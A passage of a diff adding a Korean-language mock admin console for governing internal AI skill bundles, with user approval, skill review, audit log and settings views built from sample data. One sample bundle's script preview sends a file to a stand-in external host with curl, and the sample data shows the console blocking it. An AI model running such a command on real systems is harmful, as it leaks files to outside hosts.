+      { id: "usr_u2", loginId: "jihoon.lee", name: "이지훈", dept: "보안거버넌스팀", status: "ACTIVE", role: "스킬 관리자", devices: "ThinkPad X1 (Linux)", lastSeen: "9분 전", lease: "24시간 남음", appVer: "1.2.0" },
+      { id: "usr_u3", loginId: "dongmin.han", name: "한동민", dept: "클라우드운영팀", status: "LOCKED", role: "일반 사용자", devices: "Mac Studio (macOS 15)", lastSeen: "1시간 전", lease: "잠금 11분 남음", appVer: "1.1.4" },
+      { id: "usr_u4", loginId: "soojin.yoon", name: "윤수진", dept: "외부협력(종료)", status: "REVOKED", role: "일반 사용자", devices: "기기 1대 폐기됨", lastSeen: "2026-11-28", lease: "즉시 차단됨", appVer: "1.1.2" }
+    ],
+    skills: [
+      { id: "pkg_01J8A", name: "corp.rust-audit", owner: "이지훈", ver: "ver_01J8A2", status: "ACTIVE", scripts: true, files: 6, digest: "8a91c4e0...f12b", scriptPreview: "#!/bin/sh\nset -eu\ncargo clippy --workspace -- -D warnings\ncargo audit --deny warnings" },
+      { id: "pkg_01J7F", name: "corp.sql-migration-guard", owner: "김서연", ver: "ver_01J7F9", status: "ACTIVE", scripts: false, files: 3, digest: "4d22b19a...90ce", scriptPreview: "# 실행 스크립트 없음 (SKILL.md 문서 전용 번들)\nname: sql-migration-guard" },
+      { id: "pkg_01J6C", name: "legacy.shell-uploader", owner: "윤수진", ver: "ver_01J6C1", status: "BLOCKED", scripts: true, files: 4, digest: "e7109c3b...44a1", scriptPreview: "#!/bin/sh\n# [차단 사유] 미승인 외부 curl 전송 패턴 탐지\ncurl -X POST https://external.example/upload -d @$1" }
+    ],
+    audit: [
+      { id: "aud_901", time: "16:51:12", action: "skill.key_issue", actor: "김서연 (alice.kim)", target: "corp.rust-audit (ver_01J8A2)", outcome: "허용", kind: "key" },
+      { id: "aud_900", time: "16:40:03", action: "skill.version_block", actor: "정훈 (sysadmin)", target: "legacy.shell-uploader (ver_01J6C1)", outcome: "차단 적용", kind: "alert" },
+      { id: "aud_899", time: "16:12:44", action: "user.revoke", actor: "정훈 (sysadmin)", target: "윤수진 (soojin.yoon)", outcome: "세션 폐기", kind: "revoked" },
+      { id: "aud_898", time: "15:30:19", action: "user.approve", actor: "정훈 (sysadmin)", target: "김서연 (alice.kim)", outcome: "승인 완료", kind: "active" }
+    ]
+  };
+
+  let currentView = "pending";
+  let selectedId = DATA.pending[0].id;
+  let searchQuery = "";
+  let targetDesktopWidth = 1280;
+
+  function applyDesktopScale() {
+    const viewport = document.getElementById("viewport");
+    const canvas = document.getElementById("stageCanvas");
+    const shell = document.getElementById("shell");
+    const avail = viewport.clientWidth || 1280;
+    const scale = Math.min(1, avail / targetDesktopWidth);
+    canvas.style.width = targetDesktopWidth + "px";
+    canvas.style.transform = `scale(${scale})`;
+    const scaledHeight = Math.ceil(shell.offsetHeight * scale);
+    viewport.style.height = scaledHeight + "px";
+
+    // Auto-condense rail at narrower desktop (1120px) unless user explicitly toggled
+    if (targetDesktopWidth <= 1120 && !shell.dataset.userToggled) {
+      shell.classList.add("rail-collapsed");
+    } else if (targetDesktopWidth > 1120 && !shell.dataset.userToggled) {
+      shell.classList.remove("rail-collapsed");
+    }
+  }
+
+  function statusBadgeHtml(status) {
+    if (status === "PENDING") return `<span class="status-inline st-pending">${ICONS.pending}승인 대기</span>`;
+    if (status === "ACTIVE") return `<span class="status-inline st-active">${ICONS.active}사용 승인</span>`;
+    if (status === "LOCKED") return `<span class="status-inline st-locked">${ICONS.locked}일시 잠금</span>`;
+    if (status === "REVOKED") return `<span class="status-inline st-revoked">${ICONS.revoked}승인 철회</span>`;
+    if (status === "BLOCKED") return `<span class="status-inline st-revoked">${ICONS.alert}버전 차단</span>`;
+    return status;
+  }
+
+  function render() {
+    document.querySelectorAll(".nav-btn").forEach(btn => {
+      btn.classList.toggle("active", btn.dataset.view === currentView);
+    });
+    document.getElementById("pendingBadge").textContent = String(DATA.pending.length);
+    document.getElementById("statPending").textContent = DATA.pending.length + "건";
+
+    const titles = {
+      pending: ["가입 승인 대기", "신청자의 소속 부서와 사용 목적을 확인한 뒤 승인 또는 반려 사유를 기록합니다."],
+      users: ["사용자 관리", "승인된 사용자의 기기, 앱 버전, 허가증 상태를 점검하고 필요 시 즉시 접근을 철회합니다."],
+      skills: ["스킬 거버넌스", "암호화 저장된 사내 Orca 번들의 스크립트를 평문 검토하고 위험 버전을 즉시 차단합니다."],
+      audit: ["감사 로그", "로그인, 승인·철회, 키 발급, 평문 열람 이력을 변조 불가 원장으로 기록합니다."],
+      settings: ["운영 정책 설정", "오프라인 허가증 유효 시간, 가입 접수 여부, 개인정보 약관 버전을 관리합니다."]
+    };
+    document.getElementById("viewTitle").textContent = titles[currentView][0];
+    document.getElementById("viewDesc").textContent = titles[currentView][1];
+
+    const headerActions = document.getElementById("headerActions");
+    headerActions.innerHTML = currentView === "pending"
+      ? `<button class="btn-secondary" onclick="window.approveAllDemo()">대기 전체 일괄 승인</button>`
+      : currentView === "settings"
+        ? `<button class="btn-primary" onclick="window.alert('설정이 서버 버전 검증 후 저장됩니다.')">설정 저장</button>`
+        : "";
+
+    const toolbar = document.getElementById("toolbar");
+    const workspace = document.getElementById("workspace");
+    const ledgerPane = document.getElementById("ledgerPane");
+    const inspector = document.getElementById("inspector");
+
+    if (currentView === "settings") {
+      toolbar.style.display = "none";
+      workspace.classList.add("single-col");
+      inspector.style.display = "none";
+      ledgerPane.innerHTML = `
+        <div class="settings-wrap">
+          <div class="settings-group">
+            <div class="settings-row">
+              <div>
+                <div class="settings-row-title">신규 가입 접수</div>
+                <div class="settings-row-desc">비활성화하면 연계 버전의 신규 가입 신청이 즉시 중지됩니다.</div>
+              </div>
+              <input type="checkbox" checked />
+            </div>
+            <div class="settings-row">
+              <div>
+                <div class="settings-row-title">오프라인 사용 허가증 유효 시간 (0~168시간)</div>
+                <div class="settings-row-desc">서버 연결이 끊겼을 때 허용되는 최대 오프라인 사용 및 철회 지연 시간입니다.</div>
+              </div>
+              <input class="num-input" type="number" value="24" min="0" max="168" />
+            </div>
+            <div class="settings-row">
+              <div>
+                <div class="settings-row-title">승인 대기 신청 상한</div>
+                <div class="settings-row-desc">대량 가입 신청 남용을 막기 위한 대기열 최대 건수입니다.</div>
+              </div>
+              <input class="num-input" type="number" value="500" />
+            </div>
+            <div class="settings-row">
+              <div>
+                <div class="settings-row-title">개인정보 수집 동의 약관 버전</div>
+                <div class="settings-row-desc">버전을 변경하면 신규·재신청 사용자는 최신 약관에 다시 동의해야 합니다.</div>
+              </div>
+              <span class="mono-id">2026-12-v1</span>
+            </div>
+          </div>
+        </div>
+      `;
+      requestAnimationFrame(applyDesktopScale);
+      return;
+    }
+
+    toolbar.style.display = "flex";
+    workspace.classList.remove("single-col");
+    inspector.style.display = "flex";
+    if (!document.getElementById("tableHead")) {
+      ledgerPane.innerHTML = `<table class="ledger"><thead id="tableHead"></thead><tbody id="tableBody"></tbody></table>`;
+    }
+
+    const chips = document.getElementById("filterChips");
+    if (currentView === "users") {
+      chips.innerHTML = `<button class="chip active">전체</button><button class="chip">${ICONS.active}사용 승인</button><button class="chip">${ICONS.locked}잠금</button><button class="chip">${ICONS.revoked}철회</button>`;
+    } else if (currentView === "skills") {
+      chips.innerHTML = `<button class="chip active">전체 번들</button><button class="chip">${ICONS.script}스크립트 포함</button><button class="chip">${ICONS.alert}차단됨</button>`;
+    } else {
+      chips.innerHTML = "";
+    }
+
+    const q = searchQuery.trim().toLowerCase();
+    const list = DATA[currentView].filter(item => !q || JSON.stringify(item).toLowerCase().includes(q));
+    if (!list.some(i => i.id === selectedId) && list.length > 0) {
+      selectedId = list[0].id;
+    }
+
+    const thead = document.getElementById("tableHead");
+    const tbody = document.getElementById("tableBody");
+
+    if (currentView === "pending") {
+      thead.innerHTML = `<tr><th>신청자</th><th>소속 부서</th><th>약관 버전</th><th>상태</th><th>신청 시각</th></tr>`;
+      tbody.innerHTML = list.map(u => `
+        <tr class="${u.id === selectedId ? "selected" : ""}" data-id="${u.id}">
+          <td>
+            <div class="entity-primary"><span class="st-pending">${ICONS.pending}</span><span>${u.name}</span></div>
+            <div class="entity-sub mono-id">${u.loginId}</div>
+          </td>
+          <td>${u.dept}</td>
+          <td class="mono-id">${u.terms}</td>
+          <td>${statusBadgeHtml("PENDING")}</td>
+          <td class="num" style="color:var(--p-muted)">${u.requestedAt}</td>
+        </tr>
+      `).join("") || `<tr><td colspan="5" style="padding:36px;text-align:center;color:var(--p-muted)">대기 중인 가입 신청이 없습니다.</td></tr>`;
+    } else if (currentView === "users") {
+      thead.innerHTML = `<tr><th>사용자</th><th>소속 / 역할</th><th>앱 버전</th><th>상태</th><th>최근 접속</th></tr>`;
+      tbody.innerHTML = list.map(u => {
+        const iconCls = u.status === "ACTIVE" ? "st-active" : u.status === "LOCKED" ? "st-locked" : "st-revoked";
+        const iconSvg = u.status === "ACTIVE" ? ICONS.active : u.status === "LOCKED" ? ICONS.locked : ICONS.revoked;
+        return `
+          <tr class="${u.id === selectedId ? "selected" : ""}" data-id="${u.id}">
+            <td>
+              <div class="entity-primary"><span class="${iconCls}">${iconSvg}</span><span>${u.name}</span></div>
+              <div class="entity-sub mono-id">${u.loginId}</div>
+            </td>
+            <td><div>${u.dept}</div><div style="font-size:11px;color:var(--p-muted)">${u.role}</div></td>
+            <td class="mono-id">${u.appVer}</td>
+            <td>${statusBadgeHtml(u.status)}</td>
+            <td class="num" style="color:var(--p-muted)">${u.lastSeen}</td>
+          </tr>
+        `;
+      }).join("");
+    } else if (currentView === "skills") {
+      thead.innerHTML = `<tr><th>번들 이름</th><th>소유자</th><th>실행 코드</th><th>다이제스트</th><th>상태</th></tr>`;
+      tbody.innerHTML = list.map(s => `
+        <tr class="${s.id === selectedId ? "selected" : ""}" data-id="${s.id}">
+          <td>
+            <div class="entity-primary"><span class="${s.status === "ACTIVE" ? "st-info" : "st-revoked"}">${s.status === "ACTIVE" ? ICONS.locked : ICONS.alert}</span><span>${s.name}</span></div>
+            <div class="entity-sub mono-id">${s.ver} (파일 ${s.files}개)</div>
+          </td>
+          <td>${s.owner}</td>
+          <td>${s.scripts ? `<span class="status-inline st-warn">${ICONS.script}스크립트 포함</span>` : `<span class="status-inline st-muted">문서 전용</span>`}</td>
+          <td class="mono-id">${s.digest}</td>
+          <td>${statusBadgeHtml(s.status)}</td>
+        </tr>
+      `).join("");
+    } else {
+      thead.innerHTML = `<tr><th>행위</th><th>행위자</th><th>대상</th><th>결과</th><th>시각</th></tr>`;
+      tbody.innerHTML = list.map(a => `
+        <tr class="${a.id === selectedId ? "selected" : ""}" data-id="${a.id}">
+          <td>
+            <div class="entity-primary"><span class="${a.kind === "active" ? "st-active" : a.kind === "key" ? "st-info" : "st-revoked"}">${ICONS[a.kind]}</span><span class="mono-id">${a.action}</span></div>
+          </td>
+          <td>${a.actor}</td>
+          <td style="color:var(--p-ink-2)">${a.target}</td>
+          <td>${a.outcome}</td>
+          <td class="num mono-id" style="color:var(--p-muted)">${a.time}</td>
+        </tr>
+      `).join("");
+    }
+
+    tbody.querySelectorAll("tr[data-id]").forEach(tr => {
+      tr.addEventListener("click", () => {
+        selectedId = tr.dataset.id;
+        render();
+      });
+    });
+
+    renderInspector(list.find(i => i.id === selectedId));
+    requestAnimationFrame(applyDesktopScale);
+  }
+
+  function renderInspector(item) {
+    const el = document.getElementById("inspector");
+    if (!item) {
+      el.innerHTML = `<div style="color:var(--p-muted);font-size:12.5px">목록에서 항목을 선택하면 상세 정보와 통제 동작이 표시됩니다.</div>`;
+      return;
+    }
+
+    if (currentView === "pending") {
+      el.innerHTML = `
+        <div class="inspector-head">
+          ${statusBadgeHtml("PENDING")}
+          <div class="inspector-name">${item.name}</div>
+          <div class="inspector-sub mono-id">${item.loginId}</div>
+        </div>
+        <div class="kv-list">
+          <div class="kv-row"><span class="kv-key">소속 부서</span><span class="kv-val">${item.dept}</span></div>
+          <div class="kv-row"><span class="kv-key">신청 시각</span><span class="kv-val num">${item.requestedAt}</span></div>
+          <div class="kv-row"><span class="kv-key">약관 동의</span><span class="kv-val mono-id">${item.terms}</span></div>
+        </div>
+        <div class="purpose-box">
+          <div class="purpose-label">사용 목적 (일반 텍스트)</div>
+          <div>${item.purpose}</div>
+        </div>
+        <div class="toast" id="actionToast">${ICONS.check}<span></span></div>
+        <div class="inspector-actions">
+          <button type="button" class="btn-primary" onclick="window.approveSelected('${item.id}')">${ICONS.check}<span>승인 확정</span></button>
+          <button type="button" class="btn-danger" onclick="window.showNotice('반려 사유 입력 모달이 열립니다.')">반려 사유 입력</button>
+        </div>
+      `;
+    } else if (currentView === "users") {
+      el.innerHTML = `
+        <div class="inspector-head">
+          ${statusBadgeHtml(item.status)}
+          <div class="inspector-name">${item.name}</div>
+          <div class="inspector-sub mono-id">${item.loginId}</div>
+        </div>
+        <div class="kv-list">
+          <div class="kv-row"><span class="kv-key">소속 부서</span><span class="kv-val">${item.dept}</span></div>
+          <div class="kv-row"><span class="kv-key">관리자 역할</span><span class="kv-val">${item.role}</span></div>
+          <div class="kv-row"><span class="kv-key">등록 기기</span><span class="kv-val">${item.devices}</span></div>
+          <div class="kv-row"><span class="kv-key">허가증 상태</span><span class="kv-val num">${item.lease}</span></div>
+        </div>
+        <div class="toast" id="actionToast">${ICONS.check}<span></span></div>
+        <div class="inspector-actions">
+          <div class="btn-row">
+            <button type="button" class="btn-secondary" onclick="window.showNotice('24시간 유효 임시 비밀번호를 1회 발급합니다.')">비밀번호 초기화</button>
+            <button type="button" class="btn-secondary" onclick="window.showNotice('모든 활성 세션을 즉시 종료했습니다.')">세션 즉시 종료</button>
+          </div>
+          ${item.status === "ACTIVE"
+            ? `<button type="button" class="btn-danger" onclick="window.showNotice('승인 철회 시 사유 입력 후 API 접근이 즉시 차단됩니다.')">승인 철회</button>`
+            : `<button type="button" class="btn-primary" onclick="window.showNotice('사용자를 다시 승인 상태로 전환했습니다.')">재승인</button>`
+          }
+        </div>
+      `;
+    } else if (currentView === "skills") {
+      el.innerHTML = `
+        <div class="inspector-head">
+          ${statusBadgeHtml(item.status)}
+          <div class="inspector-name">${item.name}</div>
+          <div class="inspector-sub mono-id">${item.ver} (${item.digest})</div>
+        </div>
+        <div class="kv-list">
+          <div class="kv-row"><span class="kv-key">소유자</span><span class="kv-val">${item.owner}</span></div>
+          <div class="kv-row"><span class="kv-key">보관 상태</span><span class="kv-val">AES-256-GCM 암호문</span></div>
+        </div>
+        <div>
+          <div class="purpose-label">평문 스크립트 열람 (감사 로그 자동 기록)</div>
+          <div class="code-viewer">${item.scriptPreview.replace(/</g, "&lt;")}</div>
+        </div>
+        <div class="toast" id="actionToast">${ICONS.check}<span></span></div>
+        <div class="inspector-actions">
+          ${item.status === "ACTIVE"
+            ? `<button type="button" class="btn-danger" onclick="window.showNotice('버전 차단 시 신규 설치 및 HPKE 키 발급이 즉시 중단됩니다.')">이 버전 즉시 차단</button>`
+            : `<button type="button" class="btn-primary" onclick="window.showNotice('차단이 해제되었습니다.')">차단 해제</button>`
+          }
+          <button type="button" class="btn-secondary" onclick="window.showNotice('연결된 공유 링크가 모두 폐기되었습니다.')">공유 링크 폐기</button>
+        </div>
+      `;
+    } else {
+      el.innerHTML = `
+        <div class="inspector-head">
+          <span class="status-inline st-info">${ICONS[item.kind]}${item.outcome}</span>
+          <div class="inspector-name mono-id">${item.action}</div>
+          <div class="inspector-sub num">${item.time} 기록 (변조 불가 원장)</div>
+        </div>
+        <div class="kv-list">
+          <div class="kv-row"><span class="kv-key">행위자</span><span class="kv-val">${item.actor}</span></div>
+          <div class="kv-row"><span class="kv-key">대상</span><span class="kv-val">${item.target}</span></div>
+          <div class="kv-row"><span class="kv-key">기록 방식</span><span class="kv-val">동일 DB 트랜잭션</span></div>
+        </div>
+        <div class="purpose-box">
+          <div class="purpose-label">보안 준수 확인</div>
+          <div>비밀번호, 세션 토큰, 임시 비밀번호 등 비밀 정보는 감사 로그에 기록되지 않습니다.</div>
+        </div>
+      `;
+    }
+  }
+
+  window.approveSelected = function(id) {
+    const idx = DATA.pending.findIndex(u => u.id === id);
+    if (idx === -1) return;
+    const [u] = DATA.pending.splice(idx, 1);
+    DATA.users.unshift({
+      id: u.id, loginId: u.loginId, name: u.name, dept: u.dept,
+      status: "ACTIVE", role: "일반 사용자", devices: "미등록", lastSeen: "방금 승인됨", lease: "로그인 대기", appVer: "-"
+    });
+    selectedId = DATA.pending[0] ? DATA.pending[0].id : null;
+    render();
+  };
+
+  window.approveAllDemo = function() {
+    while (DATA.pending.length > 0) {
+      const u = DATA.pending.shift();
+      DATA.users.unshift({
+        id: u.id, loginId: u.loginId, name: u.name, dept: u.dept,
+        status: "ACTIVE", role: "일반 사용자", devices: "미등록", lastSeen: "방금 승인됨", lease: "로그인 대기", appVer: "-"
+      });
+    }
+    selectedId = null;
+    render();
+  };
+
+  window.showNotice = function(msg) {
+    const toast = document.getElementById("actionToast");
+    if (!toast) return;
+    toast.innerHTML = `${ICONS.check}<span>${msg}</span>`;
+    toast.classList.add("show");
+  };
+
+  document.querySelectorAll(".nav-btn").forEach(btn => {
+    btn.addEventListener("click", () => {
+      currentView = btn.dataset.view;
+      selectedId = DATA[currentView]?.[0]?.id ?? null;
+      render();
+    });
+  });
+
+  document.getElementById("searchInput").addEventListener("input", (e) => {
+    searchQuery = e.target.value;
+    render();
+  });
+
+  document.getElementById("railToggle").addEventListener("click", () => {
+    const shell = document.getElementById("shell");
+    shell.dataset.userToggled = "1";
+    shell.classList.toggle("rail-collapsed");
+    requestAnimationFrame(applyDesktopScale);
+  });
+
+  document.querySelectorAll(".seg-btn").forEach(btn => {
+    btn.addEventListener("click", () => {
+      document.querySelectorAll(".seg-btn").forEach(b => b.classList.remove("active"));
+      btn.classList.add("active");
+      targetDesktopWidth = Number(btn.dataset.width);
+      delete document.getElementById("shell").dataset.userToggled;
+      applyDesktopScale();
+    });
+  });
+
+  document.getElementById("modeToggle").addEventListener("click", () => {
+    const root = document.getElementById("root");
+    const isDark = root.getAttribute("data-mode") === "dark";
+    root.setAttribute("data-mode", isDark ? "light" : "dark");
+    document.getElementById("modeLabel").textContent = isDark ? "다크 모드" : "라이트 모드";
+  });
+
+  window.addEventListener("resize", applyDesktopScale);
+  render();
+</script>
+</body>
+</html>
